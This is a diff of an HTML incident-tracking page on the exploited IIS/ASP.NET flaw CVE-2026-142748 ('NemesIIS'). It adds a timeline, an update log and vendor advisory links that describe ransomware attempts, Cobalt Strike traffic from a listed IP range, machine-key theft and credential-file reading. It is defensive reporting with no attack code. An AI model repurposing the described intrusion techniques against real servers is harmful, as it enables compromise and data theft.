       <li><b>August 2026</b>: Kues reviews IIS with an earlier model and finds nothing worth reporting. <span class="kind" data-kind="verified">Searchlight</span></li>
+      <li><b>Late November</b>: the loader later used in the mass campaign shows up on SQL Servers without IIS. <span class="kind" data-kind="verified">Bitdefender</span></li>
       <li><b>2 Dec</b>: Searchlight Cyber and OpenAI report the flaw to Microsoft. <span class="kind" data-kind="verified">Searchlight</span></li>
       <li><b>8 Dec</b>: Patch Tuesday. Microsoft publishes CVE-2026-142748 and the .NET Framework updates, and Azure WAF rules. Searchlight announces NemesIIS without details; VulnCheck publishes a root-cause analysis with a basic proof of concept. <span class="kind" data-kind="verified">Microsoft, Searchlight, VulnCheck</span></li>
       <li><b>8 Dec, 23:24 UTC</b>: earliest exploitation GreyNoise recorded. <span class="kind" data-kind="reported">via Searchlight, BleepingComputer</span></li>
       <li><b>9 Dec</b>: Searchlight publishes its full write-up. Huntress, Field Effect, VulnCheck and watchTowr report exploitation; CISA adds the CVE to the KEV catalog. <span class="kind" data-kind="verified">all read</span></li>
+      <li><b>9 Dec, 08:44 UTC</b>: Bitdefender's telemetry shows exploitation begin, followed within hours by one large automated campaign and attempted Mallox ransomware deployments. <span class="kind" data-kind="verified">Bitdefender</span></li>
       <li><b>9 Dec, 16:37 UTC</b>: Huntress counts more than 532 servers in about 465 organizations. <span class="kind" data-kind="verified">Huntress</span></li>
+      <li><b>9 Dec</b>: Rapid7 reports Cobalt Strike and machine-key theft. The UK's NCSC and Canada's Cyber Centre issue alerts; CERT-EU publishes its advisory. <span class="kind" data-kind="verified">all read</span></li>
     </ol>
     <h3 id="timeline-next">What's coming</h3>
     <ol class="timeline future">
@@ -523,6 +794,7 @@ Unblock-File .\Test-NemesIIS.ps1, .\NemesIIS_LeakScope.ps1
     <h2 id="updates-h">Update log</h2>
     <p class="muted-note">Newest first. Every update also appears in the <a href="../../../feed.xml">RSS feed</a>.</p>
     <ol class="update-log">
+      <li id="u-2026-12-09-1350"><time datetime="2026-12-09T13:50:00-07:00">9 Dec 2026, 13:50 MST</time> Attackers have moved past testing. Added Bitdefender's report (attempted Mallox ransomware deployments, a Cobalt Strike campaign from <code>38.33.137.0/24</code>, a print-spooler escalation, its indicator list and hashes) and Rapid7's (the beacon's settings, and attackers stealing ASP.NET machine keys to get back in after a patch). New indicator rows and checker rules. New queries: the stager from any parent back to 25 November (Bitdefender saw the loader on SQL Servers without IIS), PowerShell script blocks, the beacon in proxy and firewall logs, named pipes, and an iis2bleed log pattern; three new Sigma rules, Suricata rules from Rapid7's beacon settings, and links to Bitdefender's osquery queries. Test-NemesIIS.ps1 now checks payload files and hashes, the stager from any parent, script blocks, new accounts, tasks and services, and live connections and beacon-shaped processes; NemesIIS_LeakScope.ps1 maps ASP.NET's auto-generated machine keys to app pools. The machine-key advice is now: regenerate it if the server was exploited at all. Added the UK NCSC's and Canada's alerts, CERT-EU's advisory with an iis2bleed log pattern, and a link to Kevin Beaumont's Defender queries. Read in full: Bitdefender's advisory and indicator file, Rapid7's post, CERT-EU's and Beazley's advisories, the NCSC and Canadian alerts, Microsoft's advisory data (still "Exploited: No"). We couldn't open the NHS England and Turkish alerts.</li>
       <li id="u-2026-12-09-1246"><time datetime="2026-12-09T12:46:00-07:00">9 Dec 2026, 12:46 MST</time> First published. Read in full: Huntress's report with its 9 December update, Field Effect's report, Searchlight Cyber's announcement and full write-up, VulnCheck's analysis, watchTowr's page, Microsoft's advisory, Azure WAF rules and Exchange team post, CISA's KEV entry and NVD's record. GreyNoise, Previdian and Blackpoint numbers are via BleepingComputer. The hunting queries and scripts are ours, written from the published indicators and from what we've seen first-hand on affected servers: attackers printing environment variables, searching config files for API tokens and reading AWS credential files.</li>
     </ol>
   </section>
@@ -540,11 +812,17 @@ Unblock-File .\Test-NemesIIS.ps1, .\NemesIIS_LeakScope.ps1
       <li>Field Effect, 9 Dec 2026: <a href="https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748">"Mass exploitation of NemesIIS (CVE-2026-142748) against IIS servers"</a> (read in full, updated version)</li>
       <li>VulnCheck, 8 Dec 2026: <a href="https://www.vulncheck.com/blog/cve-2026-142748-nemesiis">"CVE-2026-142748: Microsoft .NET Framework RCE Analysis"</a> (read in full, with its Snort and Suricata rules)</li>
       <li>watchTowr, 8 Dec 2026, updated 9 Dec: <a href="https://watchtowr.com/intelligence/nemesiis-microsoft-iis-remote-code-execution-cve-2026-142748/">"Microsoft IIS ASP.NET Remote Code Execution (NemesIIS CVE-2026-142748)"</a> (read in full)</li>
+      <li>Bitdefender (Martin Zugec), 9 Dec 2026: <a href="https://www.bitdefender.com/en-us/blog/businessinsights/technical-advisory-nemesiis-rce-in-iis-and-aspnet-framework-cve-2026-142748">"Technical Advisory: NemesIIS Pre-Authentication RCE in IIS and ASP.NET Framework (CVE-2026-142748)"</a> and its <a href="https://github.com/bitdefender/malware-ioc/blob/master/2026_12-nemesiis-iocs.csv">indicator file</a> (both read in full)</li>
+      <li>Rapid7, 9 Dec 2026, updated the same day: <a href="https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/">"NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution In Microsoft .NET Framework"</a> (read in full, with its indicators section)</li>
+      <li>CERT-EU, 9 Dec 2026: <a href="https://www.cert.europa.eu/publications/security-advisories/2026-024/">Security Advisory 2026-024, "Critical Vulnerabilities in Microsoft IIS, .NET Framework and HTTP.sys"</a> (read in full)</li>
+      <li>UK National Cyber Security Centre, 9 Dec 2026: <a href="https://www.ncsc.gov.uk/news/active-exploitation-of-vulnerability-affecting-microsoft-net-framework-aspnet">"Active exploitation of vulnerability affecting Microsoft .NET Framework ASP.NET"</a>; Canadian Centre for Cyber Security, 9 Dec 2026: <a href="https://www.cyber.gc.ca/en/alerts-advisories/al26-030-critical-vulnerability-impacting-microsoft-net-framework-aspnet-cve-2026-142748">AL26-030</a> (both read in full)</li>
+      <li>Beazley Security Labs, 8 Dec 2026, updated 9 Dec: <a href="https://labs.beazley.security/advisories/BSL-A1259">BSL-A1259</a> (read in full)</li>
       <li>Corelight: <a href="https://corelight.com/blog/nemesiis-cve-2026-142748-iis-aspnet-detections">"Corelight detections for NemesIIS (CVE-2026-142748)"</a> (read in full)</li>
       <li>Kevin Beaumont on Mastodon, 8 and 9 Dec 2026: <a href="https://cyberplace.social/@GossiTheDog/117752480022771217">"get CVE-2026-142748 on your radar for immediate patching"</a>, <a href="https://cyberplace.social/@GossiTheDog/117757910369298535">"x86 folder paths don’t work on AMD64"</a>, <a href="https://cyberplace.social/@GossiTheDog/117754936576169440">"hello 1998 security"</a> (read in full). His <a href="https://doublepulsar.com/nemesiis-the-first-real-and-impactful-ai-assisted-security-vulnerability-d9ba7ec8c380">blog post on DoublePulsar</a> blocked our download; we quote it only via Help Net Security and BleepingComputer.</li>
     </ul>
     <h3>Tools and rule round-ups</h3>
     <ul class="sources">
+      <li>Kevin Beaumont: <a href="https://github.com/GossiTheDog/ThreatHunting/blob/master/AdvancedHuntingQueries/NemesIIS.ahq">NemesIIS.ahq</a>, Defender Advanced Hunting queries for IIS (read in full; not run)</li>
       <li>OffSeq: <a href="https://github.com/offseq/nemesiis-check">nemesiis-check</a> (README and queries read; not run) and <a href="https://nemesiis.org/guides/waf-and-ids-rules/">"WAF and IDS rules for NemesIIS"</a> (read in full). OffSeq is an independent firm in Riga that runs nemesiis.org.</li>
       <li>Akamai: <a href="https://www.akamai.com/blog/security-research/cve-2026-142748-unauthenticated-rce-nemesiis">"CVE-2026-142748: Defending Against Unauthenticated RCE (NemesIIS)"</a> (blocked our download; rule number from OffSeq and other write-ups)</li>
     </ul>
